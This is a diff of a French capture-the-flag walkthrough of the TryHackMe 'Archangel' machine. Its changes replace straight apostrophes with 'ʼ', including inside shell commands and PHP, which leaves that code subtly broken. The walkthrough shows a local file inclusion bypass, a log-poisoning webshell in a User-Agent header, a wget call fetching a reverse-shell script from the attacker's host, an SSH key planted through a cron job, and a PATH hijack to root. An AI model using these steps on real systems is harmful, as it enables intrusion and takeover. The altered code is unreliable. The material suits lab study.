@@ -47,15 +47,15 @@ Service detection performed. Please report any incorrect results at https://nmap
 .org/submit/ .
 Nmap done: 1 IP address (1 host up) scanned in 45.58 seconds
 
-   On repère sur le site web que l'on a un nom de domaine :
+   On repère sur le site web que lʼon a un nom de domaine :
    mafialive.thm
 
-   On ajoute alors celui-ci avec l'IP du serveur dans notre fichier hosts
+   On ajoute alors celui-ci avec lʼIP du serveur dans notre fichier hosts
    :
 ┌──(fracorbas㉿kali)-[~/Documents/VPN]
-└─$ sudo sh -c "echo '10.10.131.113' mafialive.thm >> /etc/hosts"
+└─$ sudo sh -c "echo ʼ10.10.131.113ʼ mafialive.thm >> /etc/hosts"
 ┌──(fracorbas㉿kali)-[~/Documents/VPN]
-└─$ sudo sh -c "echo '10.10.131.113' mafialive.thm >> /etc/hosts"
+└─$ sudo sh -c "echo ʼ10.10.131.113ʼ mafialive.thm >> /etc/hosts"
 
    on trouve alors un flag en utilisant le nom de domaine :
    befdb7efcb4305e2d89fefa697481924.png
@@ -68,56 +68,56 @@ Disallow: /test.php
 
    une nouvelle page.
 
-   il y a un boutton, et lorsque l'on clique dessus, on est redirigé sur
+   il y a un boutton, et lorsque lʼon clique dessus, on est redirigé sur
    cette URL :
    http://mafialive.thm/test.php?view=/var/www/html/development_testing/mr
    robot.php
 
-   Sachant que l'on est redirigé de cette façon, il est possible que l'on
+   Sachant que lʼon est redirigé de cette façon, il est possible que lʼon
    puisse faire de la LFI (Local File Inclusion).
 
    et donc, en trouvant la bonne manière de faire, on peut par exemple :
    19275e5eb16288b5d3c3a35e115688fd.png
    voir le contenu du fichier donnant tous les utilisateurs.
-   Cependant, on voit que l'URL que l'on doit utiliser est:
+   Cependant, on voit que lʼURL que lʼon doit utiliser est:
    http://mafialive.thm/test.php?view=/var/www/html/development_testing/..
    //..//..//..//etc/passwd
 
    et on ne peut pas directement le faire depuis le ?view, donc on peut
-   assumer que l'on peut uniquement afficher les éléments à partir de
-   l'URL.
+   assumer que lʼon peut uniquement afficher les éléments à partir de
+   lʼURL.
 
    et donc, on peut afficher le contenu du user.txt :
    2eeb4bc954c17853f5f19665160d5676.png
 
-   maintenant, j'ai du faire un peu de recherche :
-   En ce qui concerne l'astuce fournie par THM, elle indique que pour
+   maintenant, jʼai du faire un peu de recherche :
+   En ce qui concerne lʼastuce fournie par THM, elle indique que pour
    exploiter la vulnérabilité LFI, il est nécessaire de visualiser le code
-   source du fichier PHP. Comme nous le savons déjà, il n'est pas possible
-   de voir le code source de PHP à moins d'être administrateur ou d'avoir
+   source du fichier PHP. Comme nous le savons déjà, il nʼest pas possible
+   de voir le code source de PHP à moins dʼêtre administrateur ou dʼavoir
    une mauvaise configuration du côté du serveur.
 
-   J'ai donc cherché sur Google comment voir le code source de PHP en
-   exploitant la vulnérabilité LFI. Après quelques minutes, j'ai trouvé
+   Jʼai donc cherché sur Google comment voir le code source de PHP en
+   exploitant la vulnérabilité LFI. Après quelques minutes, jʼai trouvé
    une information concrète. Il existe des Wrappers intégrés en PHP, qui
    sont responsables de la gestion des tâches liées au protocole, comme le
-   téléchargement de données à partir d'un serveur web ou ftp, et de leur
-   exposition de manière à ce qu'elles puissent être gérées avec les
+   téléchargement de données à partir dʼun serveur web ou ftp, et de leur
+   exposition de manière à ce quʼelles puissent être gérées avec les
    fonctions de flux de PHP.
 
-   L'un de ces blogs explique comment utiliser l'un de ces wrappers pour
-   lire le code de PHP à l'aide de LFI.
+   Lʼun de ces blogs explique comment utiliser lʼun de ces wrappers pour
+   lire le code de PHP à lʼaide de LFI.
 
-   PHP:// est un wrapper qui permet d'accéder à différents flux
-   d'entrées/sorties. Nous utiliserons php://filter - il s'agit d'une
-   sorte de méta-enveloppe conçue pour permettre l'application de filtres
-   à un flux au moment de l'ouverture. Il y a plusieurs paramètres à ce
+   PHP:// est un wrapper qui permet dʼaccéder à différents flux
+   dʼentrées/sorties. Nous utiliserons php://filter - il sʼagit dʼune
+   sorte de méta-enveloppe conçue pour permettre lʼapplication de filtres
+   à un flux au moment de lʼouverture. Il y a plusieurs paramètres à ce
    wrapper, nous utiliserons convert.base64-encode/resource= - Cela
-   convertira le fichier donné en encodage base64 et l'imprimera à
-   l'écran. Mais nous devons fournir la ressource que nous voulons lire
+   convertira le fichier donné en encodage base64 et lʼimprimera à
+   lʼécran. Mais nous devons fournir la ressource que nous voulons lire
    comme un nom de fichier index.php.
 
-   Comme nous savons déjà qu'il y a un fichier dans
+   Comme nous savons déjà quʼil y a un fichier dans
    /var/www/html/development_testing/ qui est mrrobot.php, essayons ce
    wrapper sur lui.
 
@@ -130,13 +130,13 @@ Disallow: /test.php
    mais bon :
 ┌──(fracorbas㉿kali)-[~/Documents/VPN]
 └─$ echo "PD9waHAgZWNobyAnQ29udHJvbCBpcyBhbiBpbGx1c2lvbic7ID8+Cg==" | base64 -d
-<?php echo 'Control is an illusion'; ?>
+<?php echo ʼControl is an illusionʼ; ?>
 ┌──(fracorbas㉿kali)-[~/Documents/VPN]
 └─$ echo "PD9waHAgZWNobyAnQ29udHJvbCBpcyBhbiBpbGx1c2lvbic7ID8+Cg==" | base64 -d
-<?php echo 'Control is an illusion'; ?>
+<?php echo ʼControl is an illusionʼ; ?>
 
-   Donc ça signifie que le fichier mrrobot.txt ne fait qu'afficher un
-   texte, mais on peut essayer sur d'autres fichier, on sait qu'il y a un
+   Donc ça signifie que le fichier mrrobot.txt ne fait quʼafficher un
+   texte, mais on peut essayer sur dʼautres fichier, on sait quʼil y a un
    fichier test.php :
 
    et bingo :
@@ -188,12 +188,12 @@ bot.php"><button id="secret">Here is a button</button></a><br>
                 return strpos($str, $substr) !== false;
             }
             if(isset($_GET["view"])){
-            if(!containsStr($_GET['view'], '../..') && containsStr($_GET['view']
-, '/var/www/html/development_testing')) {
-                include $_GET['view'];
+            if(!containsStr($_GET[ʼviewʼ], ʼ../..ʼ) && containsStr($_GET[ʼviewʼ]
+, ʼ/var/www/html/development_testingʼ)) {
+                include $_GET[ʼviewʼ];
             }else{
 
-                echo 'Sorry, Thats not allowed';
+                echo ʼSorry, Thats not allowedʼ;
                                                 }
         }
         ?>
@@ -233,12 +233,12 @@ bot.php"><button id="secret">Here is a button</button></a><br>
                 return strpos($str, $substr) !== false;
             }
             if(isset($_GET["view"])){
-            if(!containsStr($_GET['view'], '../..') && containsStr($_GET['view']
-, '/var/www/html/development_testing')) {
-                include $_GET['view'];
+            if(!containsStr($_GET[ʼviewʼ], ʼ../..ʼ) && containsStr($_GET[ʼviewʼ]
+, ʼ/var/www/html/development_testingʼ)) {
+                include $_GET[ʼviewʼ];
             }else{
 
-                echo 'Sorry, Thats not allowed';
+                echo ʼSorry, Thats not allowedʼ;
                                                 }
         }
         ?>
@@ -252,32 +252,32 @@ bot.php"><button id="secret">Here is a button</button></a><br>
    Encore de la recherche :
    "
    Très bien, nous avons le deuxième drapeau générique et le code php. Le
-   code dit (si j'ai bien compris) que la première condition est que le
+   code dit (si jʼai bien compris) que la première condition est que le
    paramètre que nous passons ne doit pas contenir la chaîne "../../" et
-   qu'une autre condition est que le paramètre doit contenir la chaîne
-   "/var/www/html/developing_testing". C'est à cause de cette première
+   quʼune autre condition est que le paramètre doit contenir la chaîne
+   "/var/www/html/developing_testing". Cʼest à cause de cette première
    condition que nous avons utilisé la technique "..//..//..//" pour la
    contourner. Ainsi, lorsque ces deux conditions sont remplies, nous
    pouvons exploiter la LFI et obtenir un shell inversé.
 
-   J'ai regardé la section hint, il y est question de "poison". J'ai
-   cherché LFI Poison sur Google et j'ai découvert la technique du "Log
-   Poisoning". Il y a plusieurs façons d'obtenir un shell inversé via
-   l'empoisonnement de logs. Mais, pour cette pièce, nous nous en
+   Jʼai regardé la section hint, il y est question de "poison". Jʼai
+   cherché LFI Poison sur Google et jʼai découvert la technique du "Log
+   Poisoning". Il y a plusieurs façons dʼobtenir un shell inversé via
+   lʼempoisonnement de logs. Mais, pour cette pièce, nous nous en
    tiendrons à "Apache Log Poisoning".
    "
 
    Donc, on doit modifier notre user-agent :
    f5986dd160c2fe537ee112d7e030f3be.png
 
-   Il faut donc à la fois que l'on modifie notre user-agent et que l'on
+   Il faut donc à la fois que lʼon modifie notre user-agent et que lʼon
    envoie des requêtes spécifiques au serveur. Dans ce but, on peut
    récupérer les logs du serveur Apache et voir le résultat de la commande
-   que l'on a lancé.
+   que lʼon a lancé.
 GET /test.php?view=/var/www/html/development_testing/.././.././../log/apache2/ac
 cess.log&cmd=wget%20http://10.8.**.**:8000/rev.php HTTP/1.1
 Host: mafialive.thm
-User-Agent: <?php system($_GET['cmd']); ?>
+User-Agent: <?php system($_GET[ʼcmdʼ]); ?>
 Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
 Accept-Language: en-US,en;q=0.5
 Accept-Encoding: gzip, deflate
@@ -286,7 +286,7 @@ Upgrade-Insecure-Requests: 1
 GET /test.php?view=/var/www/html/development_testing/.././.././../log/apache2/ac
 cess.log&cmd=wget%20http://10.8.**.**:8000/rev.php HTTP/1.1
 Host: mafialive.thm
-User-Agent: <?php system($_GET['cmd']); ?>
+User-Agent: <?php system($_GET[ʼcmdʼ]); ?>
 Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8
 Accept-Language: en-US,en;q=0.5
 Accept-Encoding: gzip, deflate
@@ -296,8 +296,8 @@ Upgrade-Insecure-Requests: 1
    Avec ça, on envoie un fichier sur le serveur qui va nous permettre de
    prendre le contrôle.
 
-   Ensuite, on nouvre un netcat sur notre machine et on a plus qu'à aller
-   sur le fichier qu'on a déposé.
+   Ensuite, on nouvre un netcat sur notre machine et on a plus quʼà aller
+   sur le fichier quʼon a déposé.
 www-data@ubuntu:/$ cat /home/archangel/user.txt
 cat /home/archangel/user.txt
 thm{lf1_t0_rc3_1s_tr1cky}
@@ -305,11 +305,11 @@ www-data@ubuntu:/$ cat /home/archangel/user.txt
 cat /home/archangel/user.txt
 thm{lf1_t0_rc3_1s_tr1cky}
 
-   On voit ensuite, que l'on a une tâche cron :
+   On voit ensuite, que lʼon a une tâche cron :
 www-data@ubuntu:/etc/cron.weekly$ cat /etc/crontab
 cat /etc/crontab
 # /etc/crontab: system-wide crontab
-# Unlike any other crontab you don't have to run the `crontab'
+# Unlike any other crontab you donʼt have to run the `crontabʼ
 # command to install the new version when you edit this file
 # and files in /etc/cron.d. These files also have username fields,
 # that none of the other crontabs do.
@@ -330,7 +330,7 @@ t /etc/cron.monthly )
 www-data@ubuntu:/etc/cron.weekly$ cat /etc/crontab
 cat /etc/crontab
 # /etc/crontab: system-wide crontab
-# Unlike any other crontab you don't have to run the `crontab'
+# Unlike any other crontab you donʼt have to run the `crontabʼ
 # command to install the new version when you edit this file
 # and files in /etc/cron.d. These files also have username fields,
 # that none of the other crontabs do.
@@ -375,7 +375,7 @@ ali@kali" >> /home/archangel/.ssh/authorized_keys
 
    après quelques minutes, on peut se connecter :
 kali@kali:/data/Archangel/files$ ssh archangel@mafialive.thm
-Warning: Permanently added the ECDSA host key for IP address '10.10.231.1' to th
+Warning: Permanently added the ECDSA host key for IP address ʼ10.10.231.1ʼ to th
 e list of known hosts.
 Welcome to Ubuntu 18.04.5 LTS (GNU/Linux 4.15.0-123-generic x86_64)
 
@@ -407,7 +407,7 @@ drwxr-xr-x 7 archangel archangel  4096 Apr 26 14:13 ../
 archangel@ubuntu:~/secret$ cat user2.txt
 thm{h0r1zont4l_pr1v1l3g3_2sc4ll4t10n_us1ng_cr0n}
 kali@kali:/data/Archangel/files$ ssh archangel@mafialive.thm
-Warning: Permanently added the ECDSA host key for IP address '10.10.231.1' to th
+Warning: Permanently added the ECDSA host key for IP address ʼ10.10.231.1ʼ to th
 e list of known hosts.
 Welcome to Ubuntu 18.04.5 LTS (GNU/Linux 4.15.0-123-generic x86_64)
 
@@ -471,7 +471,7 @@ cp /home/user/archangel/myfiles/* /opt/backupfiles
 
 [REDACTED]
 
-   et vu que le script n'utilise pas le chemin entier de cp, on peut
+   et vu que le script nʼutilise pas le chemin entier de cp, on peut
    simplement mettre le notre dans le PATH :
 archangel@ubuntu:~/secret$ cat > cp << EOF
 > #!/bin/bash
@@ -486,7 +486,7 @@ archangel@ubuntu:~/secret$ cat > cp << EOF
 archangel@ubuntu:~/secret$ chmod +x cp
 archangel@ubuntu:~/secret$ export PATH=/home/archangel/secret:$PATH
 
-   et maintenant, lorsque l'on exécute le script, on devient root :
+   et maintenant, lorsque lʼon exécute le script, on devient root :
 archangel@ubuntu:~/secret$ ./backup
 root@ubuntu:~/secret# id
 uid=0(root) gid=0(root) groups=0(root),1001(archangel)
